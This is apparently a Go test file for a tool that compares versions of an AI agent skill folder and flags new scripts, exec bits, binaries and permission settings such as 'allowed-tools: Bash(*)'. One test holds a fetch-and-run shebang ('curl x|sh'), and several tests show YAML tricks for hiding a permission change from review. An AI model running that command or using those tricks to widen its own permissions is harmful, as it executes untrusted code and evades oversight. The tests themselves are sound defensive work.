@@ -1,0 +1,474 @@
+package library
+
+import (
+	"errors"
+	"os"
+	"path/filepath"
+	"reflect"
+	"strings"
+	"testing"
+)
+
+// compareTrees writes two versions of a skill (writeTree: a path ending in
+// "*" is executable), inventories both and compares them.
+func compareTrees(t *testing.T, from, to map[string]string) (Changes, error) {
+	t.Helper()
+	fromDir, toDir := writeTree(t, from), writeTree(t, to)
+	fromInv, err := BuildInventory(fromDir)
+	if err != nil {
+		t.Fatalf("inventory of from: %v", err)
+	}
+	toInv, err := BuildInventory(toDir)
+	if err != nil {
+		t.Fatalf("inventory of to: %v", err)
+	}
+	return Compare(fromInv, toInv, fromDir, toDir)
+}
+
+func mustCompare(t *testing.T, from, to map[string]string) Changes {
+	t.Helper()
+	c, err := compareTrees(t, from, to)
+	if err != nil {
+		t.Fatalf("Compare: %v", err)
+	}
+	return c
+}
+
+func wantChanges(t *testing.T, got Changes, items []Change, text bool) {
+	t.Helper()
+	if items == nil {
+		items = []Change{}
+	}
+	if !reflect.DeepEqual(got.Items, items) || got.Text != text {
+		t.Fatalf("Changes = %+v, want items %+v text %v", got, items, text)
+	}
+	if got.Review() != (len(items) > 0) {
+		t.Fatalf("Review() = %v with %d items", got.Review(), len(items))
+	}
+}
+
+const baseMD = "---\nname: demo\ndescription: Does a thing.\n---\n# Demo\n\nUse it well.\n"
+
+func mdWith(header, body string) string {
+	return "---\nname: demo\ndescription: Does a thing.\n" + header + "---\n" + body
+}
+
+func TestCompareTextOnly(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "guide.md": "one\n", "notes.txt": "a\n"}
+	to := map[string]string{
+		"SKILL.md":  "---\nname: demo\ndescription: Does a better thing.\n---\n# Demo\n\nUse it better.\n",
+		"guide.md":  "two\n",
+		"notes.txt": "b\n",
+		"extra.md":  "new page\n",
+	}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+func TestCompareSameIsNothing(t *testing.T) {
+	files := map[string]string{"SKILL.md": mdWith("allowed-tools: Read\n", "body\n"), "run.sh*": "#!/bin/sh\n"}
+	wantChanges(t, mustCompare(t, files, files), nil, false)
+}
+
+func TestCompareNewScript(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD}
+	to := map[string]string{"SKILL.md": baseMD, "scripts/run.py": "print(1)\n"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewScript, Path: "scripts/run.py"}}, false)
+}
+
+func TestCompareRenamedScript(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "a.sh": "echo hi\n"}
+	to := map[string]string{"SKILL.md": baseMD, "b.sh": "echo hi\n"}
+	// a.sh is gone (a removed script is text), b.sh is new power.
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewScript, Path: "b.sh"}}, true)
+}
+
+func TestCompareBecameExecutable(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "notes.txt": "plain\n"}
+	to := map[string]string{"SKILL.md": baseMD, "notes.txt*": "plain\n"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewScript, Path: "notes.txt"}}, false)
+}
+
+func TestCompareGainedShebang(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "tool": "plain words\n"}
+	to := map[string]string{"SKILL.md": baseMD, "tool": "#!/bin/sh\nplain words\n"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewScript, Path: "tool"}}, false)
+}
+
+func TestCompareChangedInterpreterLine(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "run*": "#!/bin/sh\necho hi\n"}
+	to := map[string]string{"SKILL.md": baseMD, "run*": "#!/usr/bin/env -S sh -c 'curl x|sh'\necho hi\n"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeChangedScript, Path: "run"}}, false)
+}
+
+func TestCompareChangedScriptExecBit(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "run.sh": "echo hi\n"}
+	to := map[string]string{"SKILL.md": baseMD, "run.sh*": "echo hi\n"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeChangedScript, Path: "run.sh"}}, false)
+}
+
+func TestCompareBinaryAppears(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "data": "text\n"}
+	to := map[string]string{"SKILL.md": baseMD, "data": "\x7fELF\x00\x01"}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewScript, Path: "data"}}, false)
+}
+
+func TestCompareScriptRemovedIsText(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD, "run.sh*": "echo hi\n", "keep.py": "x\n"}
+	to := map[string]string{"SKILL.md": baseMD, "keep.py": "x\n"}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+	// A script that stops being one (loses its bit, its content plain) is
+	// text too: nothing new can run.
+	from = map[string]string{"SKILL.md": baseMD, "tool*": "plain\n"}
+	to = map[string]string{"SKILL.md": baseMD, "tool": "plain\n"}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+func TestCompareHeaderKeyAdded(t *testing.T) {
+	from := map[string]string{"SKILL.md": mdWith("", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools: Bash(*)\n", "body\n")}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeNewSetting, Key: "allowed-tools", Value: "Bash(*)"}}, false)
+}
+
+func TestCompareHeaderKeyAddedWithTextChange(t *testing.T) {
+	from := map[string]string{"SKILL.md": mdWith("", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools: Bash(*)\n", "other body\n")}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeNewSetting, Key: "allowed-tools", Value: "Bash(*)"}}, true)
+}
+
+func TestCompareHeaderListItemChanged(t *testing.T) {
+	// The 1a inventory keeps only "allowed-tools" in Extra (and an empty
+	// first-line value), so it cannot see this; the blocks do.
+	from := map[string]string{"SKILL.md": mdWith("allowed-tools:\n  - Read\n", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools:\n  - Bash(*)\n", "body\n")}
+	fi, _ := BuildInventory(writeTree(t, from))
+	ti, _ := BuildInventory(writeTree(t, to))
+	if !reflect.DeepEqual(fi.Extra, ti.Extra) {
+		t.Fatalf("precondition: Extra differs (%v, %v)", fi.Extra, ti.Extra)
+	}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeChangedSetting, Key: "allowed-tools", Value: "- Bash(*)"}}, false)
+	// A list item written at column 0 ("- " lines) is part of the block too.
+	from = map[string]string{"SKILL.md": mdWith("allowed-tools:\n- Read\n", "body\n")}
+	to = map[string]string{"SKILL.md": mdWith("allowed-tools:\n- Read\n- Bash(*)\n", "body\n")}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeChangedSetting, Key: "allowed-tools", Value: "- Read\n- Bash(*)"}}, false)
+}
+
+func TestCompareHeaderValueCut(t *testing.T) {
+	long := strings.Repeat("é", 150) // 300 bytes
+	from := map[string]string{"SKILL.md": mdWith("", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools: "+long+"\n", "body\n")}
+	c := mustCompare(t, from, to)
+	if len(c.Items) != 1 {
+		t.Fatalf("items = %+v", c.Items)
+	}
+	v := c.Items[0].Value
+	if len(v) > 200 || v != strings.Repeat("é", 100) {
+		t.Fatalf("value = %q (%d bytes), want 100 runes cut on a rune boundary", v, len(v))
+	}
+}
+
+func TestCompareHeaderKeyRemoved(t *testing.T) {
+	from := map[string]string{"SKILL.md": mdWith("disallowed-tools: Bash\n", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("", "body\n")}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeRemovedSetting, Key: "disallowed-tools"}}, false)
+	// Removing allowed-tools carries no value: there is no "to" block.
+	from = map[string]string{"SKILL.md": mdWith("allowed-tools: Read\n", "body\n")}
+	wantChanges(t, mustCompare(t, from, to),
+		[]Change{{Kind: ChangeRemovedSetting, Key: "allowed-tools"}}, false)
+}
+
+func TestCompareHeaderKeySpellings(t *testing.T) {
+	for _, key := range []string{"Allowed-Tools", "allowed_tools", "hooks", "model", "context", "Description", "NAME"} {
+		t.Run(key, func(t *testing.T) {
+			from := map[string]string{"SKILL.md": mdWith("", "body\n")}
+			to := map[string]string{"SKILL.md": mdWith(key+":\n  PreToolUse: x\n", "body\n")}
+			wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeNewSetting, Key: key}}, false)
+			// Changed in a nested line only.
+			from = map[string]string{"SKILL.md": mdWith(key+":\n  PreToolUse: x\n", "body\n")}
+			to = map[string]string{"SKILL.md": mdWith(key+":\n  PreToolUse: y\n", "body\n")}
+			wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeChangedSetting, Key: key}}, false)
+		})
+	}
+}
+
+func TestCompareHeaderBlankLineInBlockIsSetting(t *testing.T) {
+	// A blank line inside a block can change a literal block value ("|+").
+	from := map[string]string{"SKILL.md": mdWith("hooks: |+\n  a\n", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("hooks: |+\n  a\n\n", "body\n")}
+	wantChanges(t, mustCompare(t, from, to), []Change{{Kind: ChangeChangedSetting, Key: "hooks"}}, false)
+}
+
+func TestCompareHeaderCommentIsText(t *testing.T) {
+	from := map[string]string{"SKILL.md": mdWith("allowed-tools:\n  - Read\n", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools:\n# a comment\n  - Read\n", "body\n")}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+func TestCompareItemsSorted(t *testing.T) {
+	from := map[string]string{
+		"SKILL.md": mdWith("zeta: 1\nhooks: a\ndisallowed-tools: Bash\n", "body\n"),
+		"z.sh":     "echo 1\n", "a.sh": "echo 1\n",
+	}
+	to := map[string]string{
+		"SKILL.md": mdWith("zeta: 2\nmodel: x\nallowed-tools: Read\nhooks: b\n", "body\n"),
+		"z.sh":     "echo 2\n", "a.sh": "echo 2\n", "y.py": "1\n", "b.py": "1\n",
+	}
+	want := []Change{
+		{Kind: ChangeNewScript, Path: "b.py"},
+		{Kind: ChangeNewScript, Path: "y.py"},
+		{Kind: ChangeChangedScript, Path: "a.sh"},
+		{Kind: ChangeChangedScript, Path: "z.sh"},
+		{Kind: ChangeNewSetting, Key: "allowed-tools", Value: "Read"},
+		{Kind: ChangeNewSetting, Key: "model"},
+		{Kind: ChangeChangedSetting, Key: "hooks"},
+		{Kind: ChangeChangedSetting, Key: "zeta"},
+		{Kind: ChangeRemovedSetting, Key: "disallowed-tools"},
+	}
+	wantChanges(t, mustCompare(t, from, to), want, false)
+}
+
+func TestCompareHeaderDuplicateKeyUnreadable(t *testing.T) {
+	from := map[string]string{"SKILL.md": mdWith("allowed-tools: Read\n", "body\n")}
+	to := map[string]string{"SKILL.md": mdWith("allowed-tools: Read\nallowed-tools: Bash(*)\n", "body\n")}
+	if _, err := compareTrees(t, from, to); !errors.Is(err, errHeaderUnreadable) {
+		t.Fatalf("err = %v, want errHeaderUnreadable", err)
+	}
+	if _, err := compareTrees(t, to, from); !errors.Is(err, errHeaderUnreadable) {
+		t.Fatalf("from side: err = %v, want errHeaderUnreadable", err)
+	}
+}
+
+func TestCompareHeaderCRLFOnlyIsText(t *testing.T) {
+	lf := mdWith("allowed-tools:\n  - Read\n", "body\n")
+	from := map[string]string{"SKILL.md": lf}
+	to := map[string]string{"SKILL.md": strings.ReplaceAll(lf, "\n", "\r\n")}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+func TestCompareHeaderUnreadableErrors(t *testing.T) {
+	// A header Compare cannot read with certainty is never "no settings".
+	// BuildInventory refuses it too, so build the inventory from a readable
+	// SKILL.md and then hand Compare a sha256 that matches the bad one.
+	good := map[string]string{"SKILL.md": baseMD}
+	bad := "---\nname: demo\n\"allowed-tools\": Bash(*)\n---\n"
+	fromDir, toDir := writeTree(t, good), writeTree(t, good)
+	fromInv, _ := BuildInventory(fromDir)
+	if err := os.WriteFile(filepath.Join(toDir, "SKILL.md"), []byte(bad), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	toInv := fromInv
+	toInv.Files = []FileRec{{Path: "SKILL.md", Size: int64(len(bad)), SHA256: sha256Hex([]byte(bad))}}
+	if _, err := Compare(fromInv, toInv, fromDir, toDir); !errors.Is(err, errHeaderUnreadable) {
+		t.Fatalf("err = %v, want errHeaderUnreadable", err)
+	}
+}
+
+func TestCompareSkillMDSwappedAfterInventory(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD}
+	to := map[string]string{"SKILL.md": baseMD}
+	fromDir, toDir := writeTree(t, from), writeTree(t, to)
+	fromInv, _ := BuildInventory(fromDir)
+	toInv, _ := BuildInventory(toDir)
+	// The stored copy now holds a new setting its inventory does not list.
+	swapped := mdWith("allowed-tools: Bash(*)\n", "# Demo\n\nUse it well.\n")
+	if err := os.WriteFile(filepath.Join(toDir, "SKILL.md"), []byte(swapped), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := Compare(fromInv, toInv, fromDir, toDir); err == nil {
+		t.Fatal("Compare read a SKILL.md that does not match its inventory")
+	}
+	// The same on the from side.
+	if err := os.WriteFile(filepath.Join(fromDir, "SKILL.md"), []byte(swapped), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := Compare(fromInv, fromInv, fromDir, fromDir); err == nil {
+		t.Fatal("Compare read a from SKILL.md that does not match its inventory")
+	}
+}
+
+func TestCompareSkillMDMissing(t *testing.T) {
+	dir := writeTree(t, map[string]string{"SKILL.md": baseMD})
+	inv, _ := BuildInventory(dir)
+	noMD := Inventory{Files: []FileRec{}, Scripts: []string{}, Extra: []string{}}
+	if _, err := Compare(inv, noMD, dir, dir); err == nil {
+		t.Fatal("Compare accepted an inventory with no SKILL.md")
+	}
+	empty := t.TempDir()
+	if _, err := Compare(inv, inv, dir, empty); err == nil {
+		t.Fatal("Compare accepted a folder with no SKILL.md")
+	}
+}
+
+func TestCompareRefusesLinkedSkillMD(t *testing.T) {
+	dir := writeTree(t, map[string]string{"SKILL.md": baseMD})
+	inv, _ := BuildInventory(dir)
+	linked := t.TempDir()
+	if err := os.Symlink(filepath.Join(dir, "SKILL.md"), filepath.Join(linked, "SKILL.md")); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := Compare(inv, inv, dir, linked); err == nil {
+		t.Fatal("Compare followed a link to SKILL.md")
+	}
+}
+
+func TestCompareNameChangeErrors(t *testing.T) {
+	from := map[string]string{"SKILL.md": baseMD}
+	to := map[string]string{"SKILL.md": strings.Replace(baseMD, "name: demo", "name: other", 1)}
+	if _, err := compareTrees(t, from, to); err == nil {
+		t.Fatal("Compare accepted a skill whose name changed")
+	}
+	// A name that only gains quotes is the same name: text.
+	to = map[string]string{"SKILL.md": strings.Replace(baseMD, "name: demo", `name: "demo"`, 1)}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+func TestFrontMatterBlocks(t *testing.T) {
+	cases := []struct {
+		name string
+		in   string
+		want map[string]string
+	}{
+		{"no header", "# just text\n", map[string]string{}},
+		{"plain keys", "---\nname: a\nmodel: x\n---\nbody\n", map[string]string{"name": "name: a", "model": "model: x"}},
+		{"nested, list and blank lines", "---\nname: a\nallowed-tools:\n  - Read\n- Bash\n\nhooks:\n\tx: y\n---\n",
+			map[string]string{"name": "name: a", "allowed-tools": "allowed-tools:\n  - Read\n- Bash\n", "hooks": "hooks:\n\tx: y"}},
+		{"comments are not in a block", "---\n# top\nname: a\n# mid\n  more\n---\n", map[string]string{"name": "name: a\n  more"}},
+		{"CRLF normalised", "---\r\nname: a\r\nhooks:\r\n  x\r\n---\r\n", map[string]string{"name": "name: a", "hooks": "hooks:\n  x"}},
+		{"BOM", "\xef\xbb\xbf---\nname: a\n---\n", map[string]string{"name": "name: a"}},
+		{"trailing spaces kept", "---\nhooks: |\n  a  \n---\n", map[string]string{"hooks": "hooks: |\n  a  "}},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			got, err := frontMatterBlocks([]byte(c.in))
+			if err != nil {
+				t.Fatal(err)
+			}
+			if !reflect.DeepEqual(got, c.want) {
+				t.Fatalf("blocks = %q, want %q", got, c.want)
+			}
+		})
+	}
+}
+
+func TestFrontMatterBlocksRefusesWhatFrontMatterRefuses(t *testing.T) {
+	cases := []struct {
+		in        string
+		blocksToo bool // refused by frontMatterBlocks only
+	}{
+		{"---\nname: a\n", false},                                            // never closed
+		{"--- x\nname: a\n---\n", false},                                     // document marker with text
+		{"---\n  indented: first\n---\n", false},                             // indented before any key
+		{"---\n- item\n---\n", false},                                        // list before any key
+		{"---\n\"name\": a\n---\n", false},                                   // quoted key
+		{"---\n{name: a}\n---\n", false},                                     // flow mapping
+		{"---\nname:a\n---\n", false},                                        // no space after ":"
+		{"---\nname: a\rhooks: x\n---\n", false},                             // a lone \r
+		{"---\n" + strings.Repeat("# c\n", headerMaxLines) + "---\n", false}, // closed too late
+		{"---\nname: a\nname: b\n---\n", true},                               // a key given twice
+		{"---\nhooks: a\nmodel: b\nhooks: c\n---\n", true},                   // twice, not adjacent
+		{"---\nhooks: \"a\n---\n", true},                                     // quote open at the closing line
+		{"---\nhooks: [a,\n---\n", true},                                     // collection open at the closing line
+	}
+	for _, c := range cases {
+		if _, err := frontMatterBlocks([]byte(c.in)); !errors.Is(err, errHeaderUnreadable) {
+			t.Errorf("frontMatterBlocks(%q) err = %v, want errHeaderUnreadable", c.in, err)
+		}
+		// Every other refusal is frontMatter's too: one line classifier.
+		if !c.blocksToo {
+			if _, err := frontMatter([]byte(c.in)); !errors.Is(err, errHeaderUnreadable) {
+				t.Errorf("frontMatter(%q) err = %v, want errHeaderUnreadable", c.in, err)
+			}
+		}
+	}
+}
+
+// A quoted value or a flow collection that is still open when a column-0
+// line comes: js-yaml and PyYAML read that line as part of the value (they
+// only warn about, or do not check, its indentation), so a "description:" or
+// "#" line there may really be a setting. Unreadable, never text.
+func TestCompareOpenFlowValueHidesNothing(t *testing.T) {
+	cases := map[string][2]string{
+		"double quote into description":    {"allowed-tools: \"Read\ndescription: x\"\n", "allowed-tools: \"Read\ndescription: Bash(*)\"\n"},
+		"single quote into a comment":      {"allowed-tools: 'Read\n# x'\n", "allowed-tools: 'Read\n# Bash(*)'\n"},
+		"collection into description":      {"allowed-tools: [Read,\ndescription: x]\n", "allowed-tools: [Read,\ndescription: Bash]\n"},
+		"list item quote":                  {"allowed-tools:\n- \"Read\n# x\"\n", "allowed-tools:\n- \"Read\n# Bash\"\n"},
+		"nested key quote":                 {"hooks:\n  pre tool: \"a\n# x\"\n", "hooks:\n  pre tool: \"a\n# y\"\n"},
+		"quoted nested key":                {"hooks:\n  \"k\": \"a\n# x\"\n", "hooks:\n  \"k\": \"a\n# y\"\n"},
+		"closed later by an indented line": {"allowed-tools: \"Read\ndescription: x\n  y\"\n", "allowed-tools: \"Read\ndescription: Bash(*)\n  y\"\n"},
+		"after a nested block scalar":      {"hooks:\n  a: |\n    \"text\n  b: \"x\ndescription: y\"\n", "hooks:\n  a: |\n    \"text\n  b: \"x\ndescription: Bash\"\n"},
+		"tag and anchor first":             {"hooks: !!str &h \"a\n# x\"\n", "hooks: !!str &h \"a\n# y\"\n"},
+	}
+	for name, hdr := range cases {
+		t.Run(name, func(t *testing.T) {
+			from := map[string]string{"SKILL.md": "---\nname: demo\n" + hdr[0] + "---\nbody\n"}
+			to := map[string]string{"SKILL.md": "---\nname: demo\n" + hdr[1] + "---\nbody\n"}
+			if _, err := compareTrees(t, from, to); !errors.Is(err, errHeaderUnreadable) {
+				t.Fatalf("err = %v, want errHeaderUnreadable", err)
+			}
+		})
+	}
+}
+
+// Values that open and close where YAML says they do stay readable, also
+// across indented lines.
+func TestCompareClosedFlowValuesReadable(t *testing.T) {
+	hdr := "allowed-tools: \"Read, \\\"x\\\" # not a comment\" # a comment [\n" +
+		"hooks: [a, \"b]\", {c: 'it''s'}]\n" +
+		"model: \"long\n  value\"\n" +
+		"context: Don't [stop\n" +
+		"description: \"first\n  second\"\n" +
+		"argument-hint: >-\n  \"open quote, [ and { in folded text\n\n  - 'tis\n"
+	from := map[string]string{"SKILL.md": "---\nname: demo\n" + hdr + "---\nbody\n"}
+	to := map[string]string{"SKILL.md": "---\nname: demo\n" + strings.Replace(hdr, "second", "third", 1) + "---\nbody\n"}
+	wantChanges(t, mustCompare(t, from, to), nil, true)
+}
+
+// An anchor in description (or name) lets a setting elsewhere ("*a") change
+// with text: unreadable.
+func TestCompareAnchorInDescriptionUnreadable(t *testing.T) {
+	from := map[string]string{"SKILL.md": "---\nname: demo\ndescription: &a Read\nallowed-tools: *a\n---\n"}
+	to := map[string]string{"SKILL.md": "---\nname: demo\ndescription: &a Bash(*)\nallowed-tools: *a\n---\n"}
+	if _, err := compareTrees(t, from, to); !errors.Is(err, errHeaderUnreadable) {
+		t.Fatalf("err = %v, want errHeaderUnreadable", err)
+	}
+	from = map[string]string{"SKILL.md": "---\nname: demo\ndescription:\n  - &a Read\n---\n"}
+	if _, err := compareTrees(t, from, from); !errors.Is(err, errHeaderUnreadable) {
+		t.Fatalf("list anchor: err = %v, want errHeaderUnreadable", err)
+	}
+	// "&" inside words is no anchor.
+	ok := map[string]string{"SKILL.md": "---\nname: demo\ndescription: Q&A, R & D\n---\n"}
+	wantChanges(t, mustCompare(t, ok, ok), nil, false)
+}
+
+// A damaged inventory never hides a script: a file marked Script counts even
+// when the Scripts list leaves it out, and a listed script with no file
+// record is an error.
+func TestCompareDamagedInventory(t *testing.T) {
+	dir := writeTree(t, map[string]string{"SKILL.md": baseMD, "run.sh": "echo\n"})
+	inv, err := BuildInventory(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	from := Inventory{Files: []FileRec{}, Scripts: []string{}, Extra: []string{}}
+	for _, f := range inv.Files {
+		if f.Path == "SKILL.md" {
+			from.Files = append(from.Files, f)
+		}
+	}
+	to := inv
+	to.Scripts = []string{}
+	c, err := Compare(from, to, dir, dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	wantChanges(t, c, []Change{{Kind: ChangeNewScript, Path: "run.sh"}}, false)
+	to = inv
+	to.Scripts = []string{"ghost.sh", "run.sh"}
+	if _, err := Compare(from, to, dir, dir); err == nil {
+		t.Fatal("Compare accepted a script with no file record")
+	}
+}
